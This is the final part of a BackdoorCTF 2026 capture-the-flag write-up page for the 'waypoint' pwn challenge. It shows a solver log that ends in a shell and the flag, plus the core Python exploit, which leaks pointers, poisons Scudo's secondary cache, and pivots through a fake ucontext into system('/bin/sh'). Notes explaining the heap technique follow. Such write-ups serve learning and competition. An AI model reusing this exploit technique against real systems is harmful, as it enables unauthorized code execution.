+<span class="go">[  55.73s] reserve 0x20000 -&gt; id 0x1d: AllocPos=0x7b91211c3030 HeaderPos=0x7b91211c2ff0; workspace_view()-&gt;mark = packet</span>
+<span class="go">[  57.11s] wake -&gt; setcontext(packet) -&gt; system("/bin/sh")</span>
+<span class="go">[  57.11s]   shell: SHELL_OK</span>
+<span class="go">[  57.11s]   shell: uid=1001(hacker) gid=1001(hacker) groups=1001(hacker)</span>
+<span class="go">[  57.11s]   shell: flag{just_when_i_thought_i_was_out,_they_pull_me_back_in!}</span>
+<span class="go">[  57.11s]   shell: __END__</span>
+<span class="go">[  57.11s] FLAG: flag{just_when_i_thought_i_was_out,_they_pull_me_back_in!}</span>
+<span class="go">[  57.11s] total 57.1s</span>
+</code></pre></div>
+<figure class="shot"><img alt="solve run" decoding="async" height="515" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/05-solve.webp" srcset="/assets/waypoint/05-solve-720.webp 720w, /assets/waypoint/05-solve.webp 1220w" width="1220"/></figure>
+<p>The core of the solver:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">python</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-python"><span class="c1"># leak: 14 assign + 14 register, then scan audit windows for "LINK!!"</span>
+<span class="n">pie</span> <span class="o">=</span> <span class="n">entry_callback</span> <span class="o">-</span> <span class="mh">0x28E0</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="n">write_ptr</span> <span class="o">-</span> <span class="mh">0x11C7F0</span>
+
+<span class="c1"># fake ucontext in packet</span>
+<span class="n">ctx</span> <span class="o">=</span> <span class="n">build_ucontext</span><span class="p">(</span><span class="n">pie</span><span class="p">,</span> <span class="n">libc</span><span class="p">)</span>
+<span class="n">r</span><span class="o">.</span><span class="n">cmd_payload</span><span class="p">(</span><span class="s2">"upload 2048"</span><span class="p">,</span> <span class="n">ctx</span><span class="p">)</span>
+
+<span class="c1"># poison the secondary cache: CommitBase = packet, CommitSize = 0x22820</span>
+<span class="n">rid</span> <span class="o">=</span> <span class="n">parse_id</span><span class="p">(</span><span class="n">r</span><span class="o">.</span><span class="n">cmd</span><span class="p">(</span><span class="s2">"reserve 131072"</span><span class="p">))</span>
+<span class="n">r</span><span class="o">.</span><span class="n">cmd_payload</span><span class="p">(</span><span class="s2">"calibrate </span><span class="si">%d</span><span class="s2"> -48 16"</span> <span class="o">%</span> <span class="n">rid</span><span class="p">,</span> <span class="n">p64</span><span class="p">(</span><span class="n">pie</span> <span class="o">+</span> <span class="mh">0x9810</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x22820</span><span class="p">))</span>
+<span class="n">r</span><span class="o">.</span><span class="n">cmd</span><span class="p">(</span><span class="s2">"release </span><span class="si">%d</span><span class="s2">"</span> <span class="o">%</span> <span class="n">rid</span><span class="p">)</span>
+<span class="n">tid</span> <span class="o">=</span> <span class="n">parse_id</span><span class="p">(</span><span class="n">r</span><span class="o">.</span><span class="n">cmd</span><span class="p">(</span><span class="s2">"reserve 131072"</span><span class="p">))</span>          <span class="c1"># header lands on workspace_view()-&gt;mark</span>
+
+<span class="n">r</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="s2">"wake"</span><span class="p">)</span>                               <span class="c1"># setcontext(packet) -&gt; system("/bin/sh")</span>
+</code></pre></div>
+
+<h2 id="7-flag">7. Flag</h2>
+<div class="flag-end"><details class="flag-spoiler">
+<summary>
+<span class="fs-icon"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><circle cx="8" cy="15" r="4"></circle><path d="m11 12 8-8M15 8l3 3M18 5l2 2"></path></svg></span>
+<span class="fs-text"><span class="fs-closed">Reveal flag</span><span class="fs-open">Flag revealed</span></span>
+<span class="fs-hint">spoiler</span>
+</summary>
+<div class="flag-body">
+<code>flag{just_when_i_thought_i_was_out,_they_pull_me_back_in!}</code>
+<button class="copy-btn" data-copy="flag{just_when_i_thought_i_was_out,_they_pull_me_back_in!}" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button>
+</div>
+</details></div>
+<p class="file-note">Solver: <code>solve.py</code> (attached). Helper scripts: <code>analyze.py</code> (recon, Scudo and libc offsets), <code>probe_session.py</code> (command tour), <code>probe_leak.py</code> (LINK in the audit window), <code>probe_poison.py</code> (cache poison and <code>mark set</code>), <code>client.py</code>. Working notes are in <code>notes.md</code>.</p>
+
+<div class="notes-block"><h2 id="8-notes-what-i-learned">8. Notes / what I learned</h2><ul>
+<li><code>audit &lt;node&gt; -512 512</code> reads the 0x200 bytes before a NODE. <code>register 128</code> and <code>assign</code> are both malloc(0x80) in Scudo class 0xa0, so a LINK's code and libc pointers end up in that window.</li>
+<li><code>calibrate -0x30 0x10</code> writes <code>CommitBase</code> and <code>CommitSize</code> of a secondary Scudo block. Releasing it caches those values, and the next large malloc computes <code>AllocPos</code> from them, so the rebuilt <code>LargeBlock::Header</code> lands wherever we point it.</li>
+<li>Placing the header at PIE+0xbff0 makes its <code>CommitBase</code> field (written with the cached <code>CommitBase = packet</code>) land on <code>workspace_view()-&gt;mark</code> at PIE+0xc000. <code>wake</code> then does <code>setcontext(packet)</code>.</li>
+<li>A fake <code>ucontext_t</code> with <code>rip = system</code>, <code>rdi = "/bin/sh"</code> and a valid <code>rsp</code> turns that into a shell.</li>
+</ul></div>
+
+      </article>
+      <div class="wu-files"><span class="wu-files-label">Solver and sources</span><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/blob/main/solve/waypoint/solve.py" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> solve.py</a><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/tree/main/solve/waypoint" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> 6 helper scripts</a><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/blob/main/writeups/waypoint/notes.md" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> notes.md</a><a class="file-link" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups/blob/main/writeups/waypoint/writeup.md" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><path d="M14 2v6h6"/></svg> markdown source</a></div>
+      <nav class="wu-next" aria-label="More write-ups"><a class="next-card" data-cat="rev" href="/writeups/understand-the-flow/"><span class="next-dir">Older solve</span><span class="next-title">Understand The Flow</span><span class="next-meta">Rev · 413 pts</span></a><a class="next-card is-next" data-cat="misc" href="/writeups/out-of-scope/"><span class="next-dir">Newer solve</span><span class="next-title">Out of Scope</span><span class="next-meta">Misc · 391 pts</span></a></nav>
+    </div>
+  </div>
+</div>
+</main>
+<footer class="site-foot">
+  <div class="wrap foot-inner">
+    <span class="foot-brand"><svg viewBox="0 0 32 32" aria-hidden="true"><rect x="1" y="1" width="30" height="30" rx="9" fill="#1a191e" stroke="rgba(255,255,255,.16)"/><path d="M10 24V13.5a6 6 0 0 1 12 0V24" fill="none" stroke="#ff8577" stroke-width="2.6" stroke-linecap="round"/><circle cx="16" cy="17" r="2.1" fill="#f5f1e8"/><rect x="15" y="18.2" width="2" height="4" rx="1" fill="#f5f1e8"/></svg> zham · 0xZen · Open division</span>
+    <nav class="foot-links" aria-label="Elsewhere">
+      <a href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups" target="_blank" rel="noopener">GitHub repo</a>
+      <a href="https://zhameer.tampugao.workers.dev/writeups" target="_blank" rel="noopener">Portfolio write-ups</a>
+      <a href="https://backdoorctf-2026-writeups.pages.dev/">backdoorctf-2026-writeups.pages.dev</a>
+    </nav>
+    <p class="foot-note">BackdoorCTF 2026 write-ups by zham. Static site, deployed on Cloudflare Pages.</p>
+  </div>
+</footer>
+
+<dialog id="lightbox" class="lightbox" aria-label="Image viewer">
+  <div class="lightbox-inner">
+    <button class="lb-close" type="button" aria-label="Close image viewer">×</button>
+    <img src="data:image/gif;base64,R0lGODlhAQABAAAAACH5BAEKAAEALAAAAAABAAEAAAICTAEAOw==" alt="">
+  </div>
+</dialog>
+</body>
+</html>
